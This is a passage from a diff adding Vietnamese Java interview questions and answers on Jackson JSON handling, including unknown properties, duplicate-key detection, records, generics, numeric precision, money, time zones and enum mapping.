+          - **Bẫy "tưởng `@JsonAlias` tự động xuất tên cũ ra JSON hoặc ưu tiên tên mới khi cả hai cùng gửi lệch nhau":** Nếu client gửi cả `"amount": 100` và `"totalAmount": 200` trong cùng một request, Jackson sẽ ghi đè theo thứ tự xuất hiện trong JSON (*last-wins*)! Nếu cần chặn xung đột khi gửi cả hai, hãy validate rõ ở setter hoặc custom deserializer.
+        readmeRelated:
+          anchorList: []
+      - index: 7
+        question: "Bạn sẽ xử lý các thuộc tính JSON không nhận diện được để cân bằng khả năng tương thích và phát hiện lỗi đầu vào như thế nào?"
+        knowledge: "Đánh đổi của DeserializationFeature.FAIL_ON_UNKNOWN_PROPERTIES và @JsonIgnoreProperties(ignoreUnknown = true): bật ignoreUnknown để hỗ trợ tolerant reader khi upstream thêm trường mới, nhưng bật fail ở API nhận đầu vào nghiêm ngặt để phát hiện sớm lỗi chính tả/sai hợp đồng."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi **tách cấu hình theo vai trò chiều đọc** bằng `ObjectReader` hoặc `@JsonIgnoreProperties`: **bật `FAIL_ON_UNKNOWN_PROPERTIES`** tại ranh giới tiếp nhận lệnh từ client (API Request) để phát hiện sớm lỗi gõ sai tên trường, và **tắt nó (`ignoreUnknown = true`)** ở phía Consumer đọc phản hồi từ dịch vụ khác hoặc Kafka event để duy trì Tolerant Reader.
+
+          **2. Bảng cân bằng chiến lược xử lý Unknown Properties:**
+
+          | Vai trò thành phần | Cấu hình khuyến nghị | Lý do kỹ thuật |
+          | :--- | :--- | :--- |
+          | **API Server nhận Request (Write/Command)** | `FAIL_ON_UNKNOWN_PROPERTIES = true` (mặc định Jackson) | Chặn sớm client gửi nhầm tên trường (`"emial"` thay vì `"email"`) |
+          | **Client / Consumer đọc Event hoặc API ngoài** | `@JsonIgnoreProperties(ignoreUnknown = true)` hoặc `FAIL_ON_UNKNOWN_PROPERTIES = false` | Cho phép producer thêm trường mới mà consumer cũ không bị sập |
+          | **Cần log/giám sát trường lạ nhưng chưa chặn** | Dùng `@JsonAnySetter` bắt khóa lạ vào `Map` để ghi log cảnh báo | Hữu ích trong giai đoạn chuyển tiếp hoặc phát hiện schema drift |
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          // Consumer doc event tu upstream: tolerant reader
+          @JsonIgnoreProperties(ignoreUnknown = true)
+          public record OrderPaidEvent(String orderId, long amountMinor) {}
+
+          // API Request DTO: strict -> tu choi thuoc tinh la ngay luc parse
+          public record CreateOrderRequest(String sku, int quantity) {}
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "Spring Boot mặc định tắt `FAIL_ON_UNKNOWN_PROPERTIES` trên `ObjectMapper` auto-configured":** Trong Spring Boot, mặc định `spring.jackson.deserialization.fail-on-unknown-properties=false`! Nhiều lập trình viên Java tưởng Jackson mặc định luôn fail khi có trường lạ, dẫn đến client gửi sai tên trường tùy chọn mà server Spring im lặng bỏ qua.
+        readmeRelated:
+          anchorList: []
+      - index: 8
+        question: "Bạn sẽ kiểm soát hiện tượng JSON có khóa trùng và tránh những cách giải thích khác nhau về giá trị cuối như thế nào?"
+        knowledge: "Rủi ro của khóa JSON trùng lặp (RFC 8259 không cấm nhưng mỗi parser chọn giá trị đầu/cuối khác nhau): bật JsonParser.Feature.STRICT_DUPLICATE_DETECTION để ném lỗi ngay khi phát hiện khóa trùng thay vì âm thầm ghi đè."
+        answer: |
+          **1. Trả lời trực diện:**
+          Vì đặc tả JSON RFC 8259 không ép mọi parser phải báo lỗi khi gặp khóa trùng (dẫn tới tình trạng parser này lấy giá trị đầu, parser kia lấy giá trị cuối), tôi bật **`StreamReadFeature.STRICT_DUPLICATE_DETECTION`** (hoặc `JsonParser.Feature.STRICT_DUPLICATE_DETECTION`) trên `ObjectMapper` để từ chối ngay payload có khóa lặp lại.
+
+          **2. Cơ chế kiểm soát khóa trùng trong Jackson:**
+          - **Bật cờ phát hiện khóa trùng nghiêm ngặt:** Khi gặp hai khóa giống hệt nhau trong cùng một JSON object (`{"role":"USER","role":"ADMIN"}`), `JsonParser` lập tức ném `JsonParseException: Duplicate field 'role'`.
+          - **Áp dụng ở cả Databind và Streaming API:** Vì đây là tính năng ở tầng `JsonFactory` (`StreamReadFeature`), nó bảo vệ đồng thời cả `readValue`, `readTree` lẫn `createParser`.
+          - **Ngăn lỗ hổng bảo mật Parser Differential:** Nếu API Gateway (dùng parser A lấy khóa đầu) kiểm tra quyền `"role":"USER"`, còn Backend Java (dùng Jackson mặc định lấy khóa cuối) đọc `"role":"ADMIN"`, kẻ tấn công có thể vượt qua bước kiểm tra của Gateway!
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          ObjectMapper strictMapper = JsonMapper.builder()
+              .enable(StreamReadFeature.STRICT_DUPLICATE_DETECTION)
+              .build();
+          // strictMapper.readTree("{\"status\":\"OK\",\"status\":\"FAIL\"}") -> nem JsonParseException!
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "nhầm lẫn khóa trùng ở hai object lồng nhau với khóa trùng trong cùng 1 object":** `STRICT_DUPLICATE_DETECTION` chỉ kiểm tra trong phạm vi **cùng một JSON object** (`DupDetector` theo từng context), nên `{"user":{"id":1},"order":{"id":2}}` vẫn hoàn toàn hợp lệ. Tuy nhiên hãy kiểm tra nhẹ chi phí hash khi cấu hình trên các payload rất lớn.
+        readmeRelated:
+          anchorList: []
+  - groupID: 3
+    groupName: "Ánh xạ đối tượng bất biến, generic và kiểu số chính xác"
+    questions:
+      - index: 0
+        question: "Bạn sẽ ánh xạ đối tượng Java bất biến hoặc record từ JSON bằng constructor và quy tắc nhận tham số ra sao?"
+        knowledge: "Cơ chế Jackson deserialization vào Java Record và lớp bất biến không có constructor rỗng: sử dụng reflection tìm canonical constructor và kết hợp ParameterNamesModule (cần cờ biên dịch -parameters) hoặc annotation tường minh để gắn từng tham số constructor với khóa JSON."
+        answer: |
+          **1. Trả lời trực diện:**
+          Với **Java `record`**, Jackson 2.12+ tự động nhận diện canonical constructor qua reflection mà không cần constructor rỗng; còn với **lớp bất biến thông thường** (nhiều constructor hoặc không phải `record`), tôi đăng ký **`ParameterNamesModule`** (kèm cờ biên dịch `-parameters`) hoặc đánh dấu tường minh **`@JsonCreator` + `@JsonProperty`**.
+
+          **2. Cơ chế ánh xạ vào Record và Immutable Class:**
+          - **Java `record`:** JVM luôn lưu tên component của `record` trong bytecode ngay cả khi không bật `-parameters`, nên Jackson tự ánh xạ được `record OrderItem(String sku, int qty)` hoàn toàn tự nhiên.
+          - **Lớp bất biến truyền thống (`final` fields, không setter):**
+            - Nếu chỉ có 1 constructor nhiều tham số và đã bật `-parameters` trong `maven-compiler-plugin` / Gradle + đăng ký `ParameterNamesModule`, Jackson tự khớp tên tham số với tên khóa JSON.
+            - Nếu lớp có nhiều constructor hoặc thiếu `-parameters`, bắt buộc dùng `@JsonCreator` và `@JsonProperty("...")`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          // 1) Java record: tu dong anh xa khong can constructor rong
+          public record MoneyDto(long amountMinor, String currency) {}
+
+          // 2) Immutable class voi ParameterNamesModule (hoac @JsonCreator)
+          public final class AccountDto {
+              private final String id;
+              private final boolean active;
+              public AccountDto(String id, boolean active) { this.id = id; this.active = active; }
+              public String getId() { return id; }
+              public boolean isActive() { return active; }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "lớp bất biến chỉ có 1 tham số constructor (single-argument constructor)":** Với constructor 1 tham số `UserDto(String name)`, `ParameterNamesModule` theo mặc định coi đó là chế độ `DELEGATING` (nhận chuỗi JSON `"An"`) thay vì `PROPERTIES` (`{"name": "An"}`)! Cần chỉ định `@JsonCreator(mode = JsonCreator.Mode.PROPERTIES)` hoặc `ParameterNamesModule(JsonCreator.Mode.PROPERTIES)` để tránh lỗi không mong muốn.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ giải thích vai trò của JsonCreator và JsonProperty khi constructor không thể được ánh xạ chỉ bằng quy ước như thế nào?"
+        knowledge: "Vai trò của @JsonCreator (chỉ định constructor hoặc static factory method làm điểm khởi tạo) kết hợp @JsonProperty('name') trên từng tham số khi lớp có nhiều constructor, tên tham số bị lược bỏ lúc biên dịch hoặc cần logic khởi tạo/validate."
+        answer: |
+          **1. Trả lời trực diện:**
+          **`@JsonCreator`** chỉ định tường minh constructor hoặc **static factory method** mà Jackson phải dùng để khởi tạo đối tượng (khi có nhiều constructor hoặc cần logic chuẩn hóa/validate lúc tạo), còn **`@JsonProperty("key")`** gắn tên khóa JSON trực tiếp lên từng tham số để không phụ thuộc vào metadata tên tham số của trình biên dịch.
+
+          **2. Khi nào bắt buộc dùng `@JsonCreator` + `@JsonProperty`:**
+          - **Lớp có nhiều constructor:** Jackson không thể tự đoán chọn constructor nào nếu không đánh dấu `@JsonCreator`.
+          - **Muốn khởi tạo qua Static Factory Method:** Ví dụ `@JsonCreator public static Email of(@JsonProperty("value") String raw)` để chuẩn hóa/validate trước khi tạo value object.
+          - **Constructor 1 tham số kiểu `PROPERTIES` vs `DELEGATING`:** Phân biệt rõ nhận JSON object (`Mode.PROPERTIES`) với nhận giá trị đơn (`Mode.DELEGATING`).
+          - **Không bật cờ `-parameters` lúc compile:** Bytecode chỉ lưu `arg0`, `arg1` nên `@JsonProperty` là bắt buộc.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public final class DateRange {
+              private final LocalDate from;
+              private final LocalDate to;
+
+              @JsonCreator(mode = JsonCreator.Mode.PROPERTIES)
+              public static DateRange of(
+                      @JsonProperty("from") LocalDate from,
+                      @JsonProperty("to") LocalDate to) {
+                  if (to.isBefore(from)) throw new IllegalArgumentException("to < from");
+                  return new DateRange(from, to);
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "quên `@JsonProperty` trên tham số khi dùng `@JsonCreator` mà không có `ParameterNamesModule`":** Jackson sẽ báo `InvalidDefinitionException: Invalid type definition ... argument #0 has no property name`. Luôn gắn `@JsonProperty` đầy đủ hoặc dùng `record` / `ParameterNamesModule`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ xác định cách Jackson lựa chọn getter, setter, field và constructor khi có nhiều đường truy cập dữ liệu như thế nào?"
+        knowledge: "Quy tắc tự động phát hiện thành phần của Jackson (VisibilityChecker / @JsonAutoDetect): mức độ ưu tiên và phạm vi truy cập mặc định (public getter/setter/constructor và public field), tránh xung đột khi một lớp có cả field, getter không khớp tên và constructor."
+        answer: |
+          **1. Trả lời trực diện:**
+          Jackson sử dụng **`VisibilityChecker`** để tự phát hiện thành phần theo quy ước mặc định: chỉ nhìn thấy **`public` getter, `public` setter, `public` field và `public` no-arg constructor** (hoặc constructor gắn `@JsonCreator`), và sẽ tự động gộp các phần trùng tên logic lại với nhau trừ khi có xung đột tên hoặc ghi đè qua `@JsonAutoDetect`.
+
+          **2. Quy tắc phát hiện và ưu tiên của Jackson:**
+          - **Mức visibility mặc định (`PropertyAccessor`):**
+            - `GETTER` / `IS_GETTER` / `SETTER` / `CREATOR`: `PUBLIC_ONLY`.
+            - `FIELD`: `PUBLIC_ONLY` (`private` field chỉ được đọc/ghi nếu có getter/setter hoặc gắn `@JsonProperty` / `@JsonAutoDetect(fieldVisibility = Visibility.ANY)`).
+          - **Xung đột tên phổ biến:** Nếu có field `private boolean isActive;` kèm getter `public boolean isActive()`, JavaBean convention cắt tiền tố `is` của getter thành tên `"active"`, trong khi `@JsonProperty` trên field lại giữ `"isActive"` → Jackson tạo ra **2 trường** trong JSON (`"active"` và `"isActive"`)!
+          - **Kiểm soát chặt bằng `@JsonAutoDetect`:** Với lớp nội bộ ưu tiên truy cập thẳng field mà không muốn gọi method phụ (`getComputedTotal()`), có thể đặt `fieldVisibility = ANY, getterVisibility = NONE, isGetterVisibility = NONE`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          @JsonAutoDetect(fieldVisibility = Visibility.ANY, getterVisibility = Visibility.NONE, isGetterVisibility = Visibility.NONE)
+          public class OrderState {
+              private String id;
+              private boolean active;
+              public String getSummaryLabel() { return id + ":" + active; } // Khong bi serialize nham thanh "summaryLabel"!
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "một method nghiệp vụ đặt tên bắt đầu bằng `get...` hoặc `is...` không gắn `@JsonIgnore`":** Ví dụ `public boolean isExpired() { ... }` hoặc `public byte[] getBytes()`. Theo quy ước JavaBean, Jackson mặc định gọi tất cả `public getX()`/`isX()` không tham số để serialize ra JSON (`"expired": false`)! Nếu không phải thuộc tính JSON, phải gắn `@JsonIgnore` hoặc tắt getter auto-detection.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ dùng TypeReference để giữ thông tin kiểu generic khi đọc danh sách hoặc map lồng nhau ra sao?"
+        knowledge: "Hiện tượng Type Erasure trong Java khiến List<Order>.class không thể biểu diễn trực tiếp, và cách dùng new TypeReference<List<Order>>() {} (lớp ẩn danh giữ siêu dữ liệu generic lúc runtime) hoặc TypeFactory.constructParametricType()."
+        answer: |
+          **1. Trả lời trực diện:**
+          Do **Type Erasure** trong Java xóa mất tham số kiểu generic lúc runtime (không viết được `List<OrderDto>.class`), tôi dùng **`new TypeReference<List<OrderDto>>() {}`** (lớp con ẩn danh giữ thông tin `ParameterizedType` trong bytecode) hoặc **`TypeFactory.constructParametricType(...)`** khi kiểu đích được truyền động.
+
+          **2. Hai cách giữ thông tin kiểu Generic trong Jackson:**
+          - **Dùng `TypeReference<T>` (Khai báo tĩnh tại điểm gọi):** Khởi tạo một anonymous subclass `new TypeReference<ApiResponse<List<OrderDto>>>() {}` để Jackson gọi `getClass().getGenericSuperclass()` đọc trọn vẹn cây kiểu lồng nhau.
+          - **Dùng `TypeFactory` (Khi tạo helper wrapper tổng quát cho nhiều kiểu `T`):** Vì không thể viết `new TypeReference<ApiResponse<T>>() {}` với `T` chưa biết lúc compile, phải truyền `Class<T>` vào và dựng `mapper.getTypeFactory().constructParametricType(ApiResponse.class, payloadClass)`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          // 1) TypeReference cho kieu generic da biet truoc:
+          List<OrderDto> orders = mapper.readValue(json, new TypeReference<List<OrderDto>>() {});
+
+          // 2) TypeFactory cho ham helper tong quat <T>:
+          JavaType type = mapper.getTypeFactory().constructParametricType(ApiResponse.class, itemClass);
+          ApiResponse<T> resp = mapper.readValue(json, type);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy kinh điển viết `mapper.readValue(json, List.class)`:** Jackson vẫn chạy thành công nhưng trả về `List<LinkedHashMap<String, Object>>` thay vì `List<OrderDto>`! Code chỉ nổ `ClassCastException: LinkedHashMap cannot be cast to OrderDto` ở runtime khi vòng lặp truy cập phần tử.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ phân biệt đọc JSON thành Map không xác định kiểu với đọc thành DTO có kiểu cụ thể theo rủi ro nào?"
+        knowledge: "Rủi ro khi deserialize vào Map<String, Object> thô: mất kiểm tra kiểu tĩnh, số nguyên/thập phân bị ép mặc định sang Integer/Long/Double, dễ sai ép kiểu lúc runtime và chấp nhận trường rác; so với DTO có kiểu cụ thể giúp phát hiện sai hợp đồng ngay lúc parse."
+        answer: |
+          **1. Trả lời trực diện:**
+          Đọc JSON vào **`Map<String, Object>`** đánh đổi sự tiện lợi ban đầu lấy **rủi ro mất an toàn kiểu tĩnh, sai lệch kiểu số ngầm (`Integer` vs `Long`, `Double` vs `BigDecimal`) và lọt dữ liệu rác**, trong khi đọc vào **DTO/Record có kiểu cụ thể** khóa chặt hợp đồng và phát hiện sai sót ngay tại ranh giới parse.
+
+          **2. Bảng so sánh rủi ro giữa `Map<String, Object>` và Typed DTO:**
+
+          | Tiêu chí rủi ro | `Map<String, Object>` | Typed DTO / Record |
+          | :--- | :--- | :--- |
+          | **Phát hiện sai kiểu / sai tên trường** | Trì hoãn tới runtime lúc `map.get("...")` (dễ `ClassCastException` hoặc `NullPointerException`) | **Fail-fast ngay lúc deserialize** (`MismatchedInputException` / `UnrecognizedPropertyException`) |
+          | **Kiểu số nhận được** | Jackson tự chọn `Integer`, `Long`, hoặc `Double` tùy giá trị (ID `100` ra `Integer`, `5_000_000_000` ra `Long`!) | Luôn cố định đúng `Long`, `BigDecimal`, `Instant` như khai báo |
+          | **Validation & Bảo mật** | Khó chạy Jakarta Validation, dễ chấp nhận trường rác không kiểm soát | Gắn trực tiếp `@NotBlank`, `@Positive`, `@Valid` và allowlist trường |
+
+          **3. Ví dụ minh họa cụ thể:**
+          - Với `Map<String, Object>`, JSON `{"userId": 42}` được Jackson parse thành `Integer(42)` — nếu code viết `(Long) map.get("userId")` sẽ nổ **`ClassCastException: Integer cannot be cast to Long`**, còn với DTO `record Req(Long userId) {}`, Jackson ánh xạ chính xác thành `Long(42L)`.
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "dùng `Map<String, Object>` cho nhanh rồi truyền thẳng qua 3 tầng Service":** Điều này biến toàn bộ hệ thống Java mất đi lợi thế static typing. Nếu payload có phần mở rộng động, nên dùng Typed DTO cho các trường cốt lõi kết hợp một trường `Map<String, String>` hoặc `JsonNode metadata` tách riêng.
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ phân tích rủi ro mất độ chính xác khi JSON chứa số nguyên lớn hoặc số thập phân có nhiều chữ số ra sao?"
+        knowledge: "Giới hạn biểu diễn 53-bit của số nguyên/thực IEEE 754 (double) và Long/Integer khi JSON chứa số rất lớn hoặc nhiều chữ số thập phân, cùng cấu hình DeserializationFeature.USE_BIG_DECIMAL_FOR_FLOATS và USE_BIG_INTEGER_FOR_INTS."
+        answer: |
+          **1. Trả lời trực diện:**
+          Khi parse số từ JSON mà không chỉ định kiểu đích chặt chẽ (như đọc vào `Object`/`Map` hoặc `double`), Jackson mặc định chuyển số thập phân sang **`Double`** (mất độ chính xác thập phân IEEE 754) và số nguyên vừa tầm sang **`Integer`/`Long`**; ngoài ra khi gửi `long` `> 2^53 - 1` sang JavaScript sẽ bị làm tròn bit thấp.
+
+          **2. Phân tích rủi ro mất chính xác theo 2 chiều:**
+          - **Chiều Deserialize vào Java (khi dùng `Object`/`Map`/`JsonNode`):**
+            - Số `19.99` hoặc `0.1234567890123456789` đọc vào `Double` bị làm tròn theo binary64.
+            - Khắc phục bằng bật `DeserializationFeature.USE_BIG_DECIMAL_FOR_FLOATS` (số thập phân → `BigDecimal`) và `USE_BIG_INTEGER_FOR_INTS` (số nguyên → `BigInteger`), hoặc cho `JsonNodeFactory.withExactBigDecimals(true)` để `DecimalNode` giữ nguyên từng chữ số.
+          - **Chiều Serialize ra JSON cho JavaScript/Trình duyệt:**
+            - `Number` trong JS chỉ chính xác đến `2^53 - 1` (`9_007_199_254_740_991`). Mọi ID 64-bit lớn hơn ngưỡng này nếu xuất dạng JSON number sẽ bị `JSON.parse()` làm tròn mất chữ số cuối.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          ObjectMapper exactMapper = JsonMapper.builder()
+              .enable(DeserializationFeature.USE_BIG_DECIMAL_FOR_FLOATS)
+              .nodeFactory(JsonNodeFactory.withExactBigDecimals(true))
+              .build();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "`JsonNode` mặc định vẫn chuẩn hóa `BigDecimal("10.00")` thành `10.0` hoặc `Double` nếu không bật `withExactBigDecimals(true)`":** Trong Jackson, `JsonNodeFactory.instance` mặc định dùng `stripTrailingZeros()` cho `DecimalNode`! Nếu dùng `JsonNode` làm trung gian cho dữ liệu tài chính/round-trip giữ scale, nhớ bật `JsonNodeFactory.withExactBigDecimals(true)`.
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Bạn sẽ chọn kiểu số Java và quy tắc chuyển đổi phù hợp để bảo toàn dữ liệu tiền tệ bằng Jackson như thế nào?"
+        knowledge: "Nguyên tắc xử lý dữ liệu tiền tệ với Jackson: sử dụng BigDecimal (hoặc lớp Money kèm đơn vị tiền tệ/minor unit), kết hợp JsonGenerator.Feature.WRITE_BIGDECIMAL_AS_PLAIN và tránh dùng float/double hoặc ép kiểu mất phần thập phân."
+        answer: |
+          **1. Trả lời trực diện:**
+          Để bảo toàn tuyệt đối dữ liệu tiền tệ trong Jackson, tôi **tuyệt đối không dùng `float`/`double`**, mà dùng **`BigDecimal`** (hoặc cặp `(long amountMinor, Currency currency)`) kết hợp bật **`StreamWriteFeature.WRITE_BIGDECIMAL_AS_PLAIN`** (tránh xuất ký hiệu khoa học `1E+6`) và **xuất dạng chuỗi JSON (`ToStringSerializer` / `@JsonFormat(shape = Shape.STRING)`)** khi giao tiếp liên ngôn ngữ cần giữ chính xác từng chữ số thập phân và scale.
+
+          **2. Bốn quy tắc vàng xử lý tiền tệ với Jackson:**
+          - **Kiểu dữ liệu Java:** Dùng `BigDecimal` (khởi tạo từ chuỗi, không bao giờ qua `double`) hoặc Value Object `Money(BigDecimal amount, String currency)`.
+          - **Tránh ký hiệu khoa học (`1.0E+7`):** Bật `JsonGenerator.Feature.WRITE_BIGDECIMAL_AS_PLAIN` để luôn xuất dạng thập phân thường (`10000000.00`).
+          - **Chọn JSON `string` vs `number` theo consumer:** Nếu consumer là JavaScript hoặc cần bảo toàn cả trailing zero (`"10.00"`), serialize `BigDecimal` thành JSON `string` (`@JsonFormat(shape = JsonFormat.Shape.STRING)` hoặc `ToStringSerializer`).
+          - **Bật `USE_BIG_DECIMAL_FOR_FLOATS`** nếu có bước đi qua `JsonNode`/`Object`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public record InvoiceAmount(
+              @JsonFormat(shape = JsonFormat.Shape.STRING)
+              BigDecimal totalAmount, // Xuat "125000.50" giu nguyen scale va khong qua double
+              String currency
+          ) {}
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gắn `@JsonSerialize(using = ToStringSerializer.class)` nhưng quên bật `WRITE_BIGDECIMAL_AS_PLAIN`":** `BigDecimal.toString()` mặc định của Java đôi khi dùng ký hiệu khoa học (`new BigDecimal("1000000").movePointLeft(10)` → `"1E-4"`), trong khi `toPlainString()` mới cho `"0.0001"`. Cần kiểm tra hoặc dùng custom serializer gọi `toPlainString()` khi cần plain decimal string.
+        readmeRelated:
+          anchorList: []
+  - groupID: 4
+    groupName: "Xử lý ngày giờ, enum và kiểu giá trị riêng"
+    questions:
+      - index: 0
+        question: "Bạn sẽ mô tả cách xử lý ngày giờ với JavaTimeModule và lựa chọn biểu diễn thời gian trong JSON như thế nào?"
+        knowledge: "Vai trò của jackson-datatype-jsr310 (JavaTimeModule) cho các kiểu java.time (Instant, LocalDate, ZonedDateTime, OffsetDateTime) và tắt SerializationFeature.WRITE_DATES_AS_TIMESTAMPS để xuất chuẩn ISO-8601 dễ đọc thay vì mảng số hoặc epoch timestamp."
+        answer: |
+          **1. Trả lời trực diện:**
+          Để làm việc với `java.time.*` (`Instant`, `LocalDate`, `OffsetDateTime`), tôi đăng ký **`JavaTimeModule`** (`jackson-datatype-jsr310`) và tắt **`SerializationFeature.WRITE_DATES_AS_TIMESTAMPS`** để xuất chuẩn **ISO-8601** (dễ đọc, rõ múi giờ, bảo toàn nano giây) thay vì mảng số `[2026, 11, 29]` hay số thực epoch.
+
+          **2. Tại sao phải đăng ký `JavaTimeModule` & tắt `WRITE_DATES_AS_TIMESTAMPS`:**
+          - **Mặc định không có `JavaTimeModule`:** `ObjectMapper` thuần sẽ ném `InvalidDefinitionException: Java 8 date/time type java.time.Instant not supported by default`.
+          - **Mặc định `WRITE_DATES_AS_TIMESTAMPS = true`:** `LocalDate` bị xuất thành mảng `[2026, 11, 29]`, còn `Instant` bị xuất thành số thập phân giây `1795948800.123456000` (dễ bị JS/parser khác làm tròn hoặc mất nano giây!).
+          - **Chuẩn khuyến nghị:** Tắt `WRITE_DATES_AS_TIMESTAMPS` để `Instant` xuất `"2026-11-29T12:00:00.123456Z"` và `LocalDate` xuất `"2026-11-29"`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          ObjectMapper timeMapper = JsonMapper.builder()
+              .addModule(new JavaTimeModule())
+              .disable(SerializationFeature.WRITE_DATES_AS_TIMESTAMPS)
+              .build();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "bật `WRITE_DATES_AS_TIMESTAMPS` hoặc dùng `java.util.Date` cũ":** `java.util.Date` không thread-safe với `SimpleDateFormat` và chỉ giữ độ phân giải mili-giây. Với API hiện đại, luôn dùng `Instant`/`OffsetDateTime`/`LocalDate` kèm `JavaTimeModule` và định dạng ISO-8601.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ kiểm tra tác động của múi giờ và định dạng ngày giờ đến round-trip giữa Java và JSON ra sao?"
+        knowledge: "Ảnh hưởng của múi giờ và định dạng trong round-trip: tách biệt mốc thời gian tuyệt đối (Instant/OffsetDateTime) với thời gian không múi giờ (LocalDateTime), lưu ý cấu hình DeserializationFeature.ADJUST_DATES_TO_CONTEXT_TIME_ZONE và @JsonFormat(pattern, timezone)."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi kiểm tra đồng thời **tính bảo toàn mốc thời gian tuyệt đối (`Instant` / `OffsetDateTime`)** và **tính bảo toàn múi giờ gốc** khi đi qua các JVM ở múi giờ khác nhau, đặc biệt chú ý cờ **`DeserializationFeature.ADJUST_DATES_TO_CONTEXT_TIME_ZONE`** vì mặc định nó tự quy đổi `OffsetDateTime`/`ZonedDateTime` về múi giờ `ObjectMapper` (thường là UTC) làm mất offset ban đầu!
+
+          **2. Hai bẫy múi giờ quan trọng khi round-trip với Jackson:**
+          - **`LocalDateTime` cho thời điểm giao dịch:** Thiếu offset nên `"2026-11-29T14:00:00"` hiểu khác nhau hoàn toàn giữa server ở Việt Nam và server ở Đức. Chỉ dùng `LocalDateTime` cho lịch cục bộ không gắn mốc tuyệt đối; giao dịch phân tán bắt buộc dùng `Instant` hoặc `OffsetDateTime`.
+          - **`ADJUST_DATES_TO_CONTEXT_TIME_ZONE` (mặc định `true`):** Nếu JSON gửi `"2026-11-29T14:00:00+07:00"` vào `OffsetDateTime` trên server UTC, Jackson mặc định chuyển thành `2026-11-29T07:00:00Z`! Nếu cần giữ nguyên `+07:00` để round-trip `equals()` khớp nguyên vẹn, phải **disable** cờ này.
+          - **`@JsonFormat(pattern, timezone)`:** Không chỉ định `timezone` trên `Date` hoặc định dạng tùy biến sẽ lấy múi giờ hệ điều hành.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          ObjectMapper preserveOffsetMapper = JsonMapper.builder()
+              .addModule(new JavaTimeModule())
+              .disable(SerializationFeature.WRITE_DATES_AS_TIMESTAMPS)
+              .disable(DeserializationFeature.ADJUST_DATES_TO_CONTEXT_TIME_ZONE) // Giu nguyen +07:00
+              .build();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "kiểm thử round-trip bằng `OffsetDateTime.equals()` khi `ADJUST_DATES_TO_CONTEXT_TIME_ZONE = true`":** `2026-11-29T14:00:00+07:00` và `2026-11-29T07:00:00Z` biểu diễn cùng một `Instant` (`isEqual()` là `true`), nhưng `OffsetDateTime.equals()` trả `false` vì khác `ZoneOffset`! Hãy kiểm tra test trên máy đặt `TZ=Asia/Ho_Chi_Minh` lẫn `TZ=UTC`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ tùy biến cách xuất enum ra JSON và đọc tên enum cũ như thế nào khi hợp đồng dữ liệu thay đổi?"
+        knowledge: "Chiến lược ánh xạ Enum linh hoạt: kết hợp @JsonValue để xuất mã ổn định (thay vì name() hay ordinal() dễ gãy), @JsonCreator để nhận mã cũ hoặc xử lý fallback, và @JsonEnumDefaultValue với READ_UNKNOWN_ENUM_VALUES_USING_DEFAULT_VALUE."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi không để Jackson dùng `ordinal()` (số thứ tự dễ gãy khi chèn hằng số) và cũng tránh phụ thuộc cứng vào tên hằng số Java (`name()`); thay vào đó tôi dùng **`@JsonValue`** để xuất mã hợp đồng ổn định, **`@JsonCreator`** (hoặc `@JsonAlias`) để nhận mã cũ tương thích ngược, và **`@JsonEnumDefaultValue`** để hứng giá trị mới lạ ở consumer cũ.
+
+          **2. Chiến lược ánh xạ Enum an toàn theo từng chiều:**
+          - **Chiều Serialize (Java → JSON):** Đặt `@JsonValue` lên `getWireCode()` để tách tên biến Java khỏi mã chuỗi công khai trên API (nhờ vậy đổi tên hằng số enum Java không làm vỡ JSON). Tuyệt đối tắt/tránh xuất enum dạng số (`WRITE_ENUMS_USING_INDEX`).
+          - **Chiều Deserialize (JSON → Java) khi đổi mã hoặc nhận mã cũ:** Viết `@JsonCreator public static OrderState fromWire(String raw)` chấp nhận cả mã mới lẫn mã cũ (ví dụ `"CANCELED"` và `"CANCELLED"`).
+          - **Forward Compatibility (Consumer cũ gặp enum mới):** Đánh dấu hằng số dự phòng bằng `@JsonEnumDefaultValue` (`UNKNOWN`) và bật `DeserializationFeature.READ_UNKNOWN_ENUM_VALUES_USING_DEFAULT_VALUE`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public enum OrderState {
+              CREATED("created"),
+              CANCELLED("cancelled"),
+              @JsonEnumDefaultValue UNKNOWN("unknown");
+
